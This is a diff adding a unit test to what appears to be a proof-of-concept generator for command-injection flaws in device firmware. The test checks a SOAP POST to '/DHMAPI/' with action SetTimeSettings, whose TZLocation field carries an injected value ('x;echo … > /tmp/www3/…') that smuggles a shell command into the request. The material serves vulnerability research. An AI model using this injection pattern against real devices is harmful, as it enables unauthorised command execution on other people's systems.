@@ -86,5 +86,23 @@ class TestFpathActionParam(unittest.TestCase):
             chain, endpoint={"uri": "/foo", "params": []}, cmd="id"), [])
 
 
+class TestSetTimeSettingsActionParam(unittest.TestCase):
+    def test_tzlocation_soap_request_shape(self):
+        chain = {"function": "sub_45EFE0", "address": "0x45efe0",
+                 "source_api": "action_parameter", "source_param": "TZLocation",
+                 "sink": "system", "sink_category": "ci", "via": "v5"}
+        reqs = poc_build.build_requests(
+            chain, endpoint={"uri": "/DHMAPI/", "params": ["TZLocation"]},
+            cmd="echo R32_TZ_DYN_OK > /tmp/www3/r32_tz_dynproof.txt")
+        self.assertEqual(len(reqs), 1)
+        req = reqs[0]
+        self.assertEqual(req["method"], "POST")
+        self.assertEqual(req["path"], "/DHMAPI/")
+        self.assertEqual(req["headers"]["API-ACTION"], "SetTimeSettings")
+        self.assertRegex(req["headers"]["API-AUTH"], r"^[0-9A-F]{64} \d+$")
+        self.assertIn("<TZLocation>x;echo R32_TZ_DYN_OK > /tmp/www3/r32_tz_dynproof.txt</TZLocation>", req["body"])
+        self.assertIn("<NTP>true</NTP>", req["body"])
+
+
 if __name__ == "__main__":
     unittest.main()
